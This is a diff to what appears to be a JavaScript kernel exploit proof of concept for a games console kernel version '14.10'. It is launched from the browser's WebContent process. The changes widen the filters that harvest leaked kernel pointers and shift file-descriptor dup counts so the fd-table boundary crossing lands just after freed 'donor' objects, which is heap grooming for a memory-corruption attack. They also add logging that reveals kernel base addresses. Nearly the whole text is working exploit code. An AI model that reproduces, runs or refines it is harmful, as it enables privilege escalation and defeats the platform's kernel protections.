@@ -275,7 +275,7 @@ function p1410DupRaw(t, fd, count) {
   return arr;
 }
 function p1410Scan(addr, pages) {
-  const res = {pat:0, zero:0, kptr:0, other:0, pages:'', cap4k:[], cap8k:[], cap16k:[], tails:[], ptrs:[]};
+  const res = {pat:0, zero:0, kptr:0, other:0, pages:'', cap4k:[], cap8k:[], cap16k:[], tails:[], ptrs:[], capInfo:[], nearTails:[], deep:[], zeroPages:0};
   let b;
   try { b = read_buffer(addr, pages * P1410_SZ); } catch (e) { res.err = String(e); return res; }
   let ps = [];
@@ -293,12 +293,34 @@ function p1410Scan(addr, pages) {
       else if (x === 0n) pz++;
       else if (x >= 0x800000000n) { pk++; res.kptr++; }
       else { po++; res.other++; }
-      if (x !== 0n && (x & 0x3fffn) === 0n && x >= 0xffff800000000000n && x < 0xffffffff00000000n) {
-        if (res.ptrs.length < 20) res.ptrs.push(`p${pg}+0x${oo.toString(16)}=0x${x.toString(16)}`);
+      // 2026-12-20: widened like LNKtwo's 4b44a95/3ede041 (probe756) — the old
+      // 0xffffffff00000000 upper bound excluded 14.10 kernel .text pointers
+      // (P1410S sigs e.g. 0xffffffffde5b3db7). Cap 20->64 for the candidate pool.
+      if (x !== 0n && (x & 0x3fffn) === 0n && x >= 0xffff800000000000n && x < 0x10000000000000000n) {
+        if (res.ptrs.length < 64) res.ptrs.push(`p${pg}+0x${oo.toString(16)}=0x${x.toString(16)}`);
         if (oo === 8) tail8 = x;
       }
     }
-    if (tail8 !== null && pz >= 2040 && tail8 >= 0xffffff8000000000n && tail8 < 0xffffffc000000000n && res.tails.length < 10) res.tails.push({pg, off:8, val:tail8.toString(16), big:tail8, zero:pz});
+    // 2026-12-20: tail window widened to the full kernel VA range. LNKtwo only
+    // raised the upper bound (0xffffffc000000000 -> 0x10000000000000000), but on
+    // this console the leaked heap/dmap pointers sit at 0xffffde8e... which is
+    // BELOW the old 0xffffff8000000000 lower bound and was rejected as well.
+    if (tail8 !== null && pz >= 2040 && tail8 >= 0xffff800000000000n && tail8 < 0x10000000000000000n && res.tails.length < 10) res.tails.push({pg, off:8, val:tail8.toString(16), big:tail8, zero:pz});
+    if ((cap === 0x1000 || cap === 0x2000 || cap === 0x4000) && res.capInfo.length < 8) res.capInfo.push(`p${pg}:z${pz}:v0=0x${cap.toString(16)}:v8=0x${p1410U64(b, base + 8).toString(16)}:v10=0x${p1410U64(b, base + 0x10).toString(16)}`);
+    if (pz === P1410_SZ / 8) res.zeroPages++;
+    const v8raw = p1410U64(b, base + 8);
+    if (pz >= 1500 && v8raw !== 0n && res.nearTails.length < 12) res.nearTails.push(`p${pg}:z${pz}:v0=0x${p1410U64(b, base).toString(16)}:v8=0x${v8raw.toString(16)}:v10=0x${p1410U64(b, base + 0x10).toString(16)}`);
+    if (pz >= 1980 && res.deep.length < 12) {
+      let nz = '';
+      if (pz < P1410_SZ / 8) {
+        let cnt = 0;
+        for (let oo = 0; oo < P1410_SZ && cnt < 5; oo += 8) {
+          const x = p1410U64(b, base + oo);
+          if (x !== 0n) { nz += (nz ? ',' : '') + `+0x${oo.toString(16)}=0x${x.toString(16)}`; cnt++; }
+        }
+      }
+      res.deep.push(`p${pg}:z${pz}:v0=0x${p1410U64(b, base).toString(16)}:v8=0x${v8raw.toString(16)}:v10=0x${p1410U64(b, base + 0x10).toString(16)}${nz ? ':nz=' + nz : ''}`);
+    }
     res.pat += pp; res.zero += pz;
     let tag = '.';
     if (pp === P1410_SZ / 8) tag = 'A';
@@ -688,14 +710,22 @@ function poc_run() {
   if (R === 9) {
     if (q.stop) return [p1410E()];
     const calls = [];
-    calls.push({ raw: p1410DupRaw(t, q.zeroFd, 82), tag: 'd9a' });
+    // 2026-12-20: align the fd-table growth boundary with the donor free.
+    // Both reference successes had firstDup=14 / preEndFd=4013: d9a (82 dups)
+    // ended at fd 4095, then the donors were freed, then d9b crossed fd 4096.
+    // This console has 5 extra open WebContent fds -> firstDup=17 / preEndFd=4016,
+    // so the 4096 crossing happened INSIDE d9a, before the victims were freed.
+    // Shift the d9a/d9b split so the crossing happens right after the free again
+    // (total dups stays 680).
+    const fdShift = Math.max(0, Math.min(60, ((q.preEndFd > 0 ? q.preEndFd : 4013) - 4013)));
+    calls.push({ raw: p1410DupRaw(t, q.zeroFd, 82 - fdShift), tag: 'd9a' });
     calls.push(p1410S(74, [P1410_P, P1410_VPLEN, P1410_PROT_R | P1410_PROT_W | P1410_PROT_GPU_R], 'mprotectCOW'));
     calls.push(p1410S(74, [P1410_P, P1410_VPLEN, P1410_PROT_R | P1410_PROT_W | P1410_PROT_GPU_R | P1410_PROT_GPU_W], 'mprotectGPUW'));
     calls.push(p1410S(480, [q.shmFd, 0], 'trunc0'));
     calls.push(p1410S(74, [P1410_P2, P1410_VPLEN, P1410_PROT_R | P1410_PROT_W | P1410_PROT_GPU_R], 'mprotectCOW2'));
     calls.push(p1410S(74, [P1410_P2, P1410_VPLEN, P1410_PROT_R | P1410_PROT_W | P1410_PROT_GPU_R | P1410_PROT_GPU_W], 'mprotectGPUW2'));
     calls.push(p1410S(480, [q.shm2Fd, 0], 'trunc2'));
-    calls.push({ raw: p1410DupRaw(t, q.zeroFd, 598), tag: 'd9b' });
+    calls.push({ raw: p1410DupRaw(t, q.zeroFd, 598 + fdShift), tag: 'd9b' });
     calls.push(p1410E());
     q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
     return calls;
@@ -711,8 +741,12 @@ function poc_run() {
   if (R === 15) {
     if (q.stop) return [p1410E()];
     const calls = [];
-    calls.push({ raw: p1410DupRaw(t, q.zeroFd, 98), tag: 'd15a' });
-    calls.push({ raw: p1410DupRaw(t, q.zeroFd, 41), tag: 'd15b' });
+    // Same alignment for the 8192 fd-table boundary: reference crossed it on the
+    // first dup of d15b (preEndFd=4013); shift the d15a/d15b split by the same
+    // fdShift so the crossing position relative to the free matches (total 139).
+    const fdShift15 = Math.max(0, Math.min(60, ((q.preEndFd > 0 ? q.preEndFd : 4013) - 4013)));
+    calls.push({ raw: p1410DupRaw(t, q.zeroFd, 98 - fdShift15), tag: 'd15a' });
+    calls.push({ raw: p1410DupRaw(t, q.zeroFd, 41 + fdShift15), tag: 'd15b' });
     calls.push(p1410S(41, [q.zeroFd], 'dupEnd'));
     calls.push(p1410S(4, [q.sv0, q.pm4, P1410_PAGES * 0x1c], 'writeCmdR3'));
     calls.push(p1410S(3, [q.sv1, P1410_CMD, P1410_PAGES * 0x1c], 'readCmdR3'));
@@ -1320,7 +1354,8 @@ function poc_done() {
   if (R === 9) {
     if (q.stop) { p1410Sync('P1410D2', 'stopped'); return false; }
     const err = p1410ReadErrno(v, q);
-    p1410Sync('P1410D2', `mpc=${rv('mprotectCOW')}|mpg=${rv('mprotectGPUW')}|tr0=${rv('trunc0')}|mpc2=${rv('mprotectCOW2')}|mpg2=${rv('mprotectGPUW2')}|tr2=${rv('trunc2')}|err=${err}`);
+    const fdShiftDbg = Math.max(0, Math.min(60, ((q.preEndFd > 0 ? q.preEndFd : 4013) - 4013)));
+    p1410Sync('P1410D2', `mpc=${rv('mprotectCOW')}|mpg=${rv('mprotectGPUW')}|tr0=${rv('trunc0')}|mpc2=${rv('mprotectCOW2')}|mpg2=${rv('mprotectGPUW2')}|tr2=${rv('trunc2')}|preEndFd=${q.preEndFd}|fdShift=${fdShiftDbg}|d9a=${82 - fdShiftDbg}|d9b=${598 + fdShiftDbg}|err=${err}`);
     return false;
   }
   if (R >= 10 && R <= 14) return false;
@@ -1413,7 +1448,7 @@ function poc_done() {
       note = `kBase=0x${kBase.toString(16)}|k24=0x${k24.toString(16)}|realFp=0x${realFp.toString(16)}|p24=${p24pg}|tail=${useC2?'c2':'c1'}|targets=${q.targets.length}|cands=${q.candFds.join(',')}`;
     }
     const tsum = q.targets.map(t => `${t.region}:${t.pg}:s=0x${t.s.toString(16)}:st=0x${t.start.toString(16)}:c=${t.cands.join(',')}`).join(';');
-    p1410Sync('P1410E', `firstDup=${start}|lastDup=${end}|range=${start}..${end}:${cnt}:${q.closeEnabled ? 1 : 0}|c1cap8k=${c1.cap8k.join(',')}|c1cap16k=${c1.cap16k.join(',')}|c2cap8k=${c2.cap8k.join(',')}|c2cap16k=${c2.cap16k.join(',')}|tails=${q.leakCand.join(';')}|tcount=${q.targets.length}|targets=${tsum}|note=${note}|err=${err}`);
+    p1410Sync('P1410E', `firstDup=${start}|lastDup=${end}|range=${start}..${end}:${cnt}:${q.closeEnabled ? 1 : 0}|c1cap8k=${c1.cap8k.join(',')}|c1cap16k=${c1.cap16k.join(',')}|c2cap8k=${c2.cap8k.join(',')}|c2cap16k=${c2.cap16k.join(',')}|tails=${q.leakCand.join(';')}|tcount=${q.targets.length}|c1info=${c1.capInfo.join(';')}|c2info=${c2.capInfo.join(';')}|c1near=${c1.nearTails.join(';')}|c2near=${c2.nearTails.join(';')}|c1z=${c1.zeroPages}|c2z=${c2.zeroPages}|c1ptrs=${c1.ptrs.join(',')}|c2ptrs=${c2.ptrs.join(',')}|c1deep=${c1.deep.join(';')}|c2deep=${c2.deep.join(';')}|c1pages=${c1.pages}|c2pages=${c2.pages}|targets=${tsum}|note=${note}|err=${err}`);
     return false;
   }
   if (R === 16) return false;
